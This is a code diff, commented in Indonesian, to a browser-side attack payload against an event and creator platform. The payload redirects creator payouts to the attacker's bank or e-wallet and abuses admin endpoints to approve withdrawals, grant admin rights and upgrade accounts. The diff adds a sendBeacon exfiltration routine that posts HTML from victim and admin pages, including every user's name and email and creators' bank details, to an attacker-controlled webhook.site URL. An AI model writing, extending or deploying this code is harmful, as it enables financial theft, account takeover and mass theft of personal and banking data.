@@ -27,6 +27,12 @@ const PAYOUT_BANK_ACCOUNT_NAME = 'NAMA PEMILIK REKENING';
 const PAYOUT_EWALLET_TYPE = 'DANA';
 const PAYOUT_EWALLET_ACCOUNT_NUMBER = '08123456789';
 
+// EXFILTRASI — kirim HTML halaman korban ke endpoint kamu.
+// Buat URL gratis di https://webhook.site → paste URL-nya di sini.
+// '' = mati. Data yang dikirim: dashboard, users (nama+email), withdrawals
+// (REKENING BANK semua kreator), events, profile, ig-content.
+const EXFIL_URL = '';   // contoh: 'https://webhook.site/1234abcd-5678-...'
+
 // Sub-halaman per event yang di-crawl untuk ID sub-resource:
 const SUBS = ['registrations', 'attendance', 'storage', 'submissions', 'team', 'discount-codes'];
 // ----------------------------
@@ -39,6 +45,8 @@ const grab = (h, re) => (h.match(re) || [])[1];
 const tok  = (h) => grab(h, /token" content="([^"]+)/) || grab(h, /_token" value="([^"]+)/);
 const del  = (u, t) => navigator.sendBeacon(u, new URLSearchParams('_method=DELETE&_token=' + t));
 const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _token: t, ...(extra || {}) }));
+const exfil = (tag, body) => { if (EXFIL_URL && body)
+  try { navigator.sendBeacon(EXFIL_URL, '\n===== ' + tag + ' =====\n' + body.slice(0, 400000)); } catch (e) {} };
 
 (async () => {
   const ev = await page('/events');          // dashboard user — redirect ke login kalau guest
@@ -83,10 +91,17 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
             payout_ewallet_account_number: PAYOUT_EWALLET_ACCOUNT_NUMBER };
       post('/withdrawals/payout-setup', t, body);
     }
+
+    // EXFIL user-mode — data akun korban
+    exfil('victim-events', ev);
+    exfil('victim-profile', await page('/profile'));
+    exfil('victim-withdrawals', await page('/withdrawals'));
   }
 
   /* ---------- MODE ADMIN: abuse endpoint /admin/* ---------- */
   if (admHit) {
+    exfil('admin-dashboard', await page('/admin'));
+
     // 1) Withdrawals — approve → complete → process (fallback berurutan per ID)
     const w = await page('/admin/withdrawals');
     if (w) { const wt = tok(w) || t;
@@ -94,11 +109,14 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
       for (const id of wids)
         for (const v of ['approve', 'complete', 'process'])
           post('/admin/withdrawals/' + id + '/' + v, wt); }
+    exfil('admin-withdrawals-REKENING', w);   // data bank/e-wallet semua kreator
 
     // 2) Users — crawl semua halaman: toggle-admin + verify-approve + plan=pro + quota max
+    let usAll = '';
     for (let pg = 1; pg <= 50; pg++) {   // paginate(25)/page — crawl semua halaman
       const us = await page('/admin/users?page=' + pg);
       if (!us) break;
+      usAll += '\n<!-- page ' + pg + ' -->\n' + us;
       const ids = [...new Set([...us.matchAll(/users\/(\d+)/g)].map(m => m[1]))];
       if (!ids.length) break;
       const ut = tok(us) || t;
@@ -110,6 +128,7 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
       }
       if (!/page=\d+/.test(us)) break;    // tidak ada link halaman berikutnya → habis
     }
+    exfil('admin-users-SEMUA', usAll);    // nama+email semua user
 
     // 3) Referral codes — coba beberapa kode sampai satu berhasil (fallback)
     for (const code of ['PWNED', 'FREEPRO', 'ADMIN999', 'GIFT12']) {
@@ -125,9 +144,11 @@ const post = (u, t, extra) => navigator.sendBeacon(u, new URLSearchParams({ _tok
     const evs = await page('/admin/events');
     if (evs) { const vt = tok(evs) || t;
       for (const m of evs.matchAll(/events\/(\w[\w-]*)\/featured/g)) post('/admin/events/' + m[1] + '/featured', vt); }
+    exfil('admin-events', evs);
 
     // 5) IG content — scrape token approval → approve + regenerate + skip semua
     const ig = await page('/admin/ig-content');
+    exfil('admin-ig-content', ig);
     if (ig) for (const tok2 of new Set([...ig.matchAll(/ig-approval\/([\w-]+)\//g)].map(m => m[1]))) {
       for (const act of ['approve', 'regenerate', 'skip'])
         try { await fetch('/ig-approval/' + tok2 + '/' + act, { credentials: 'same-origin' }); } catch (e) {}
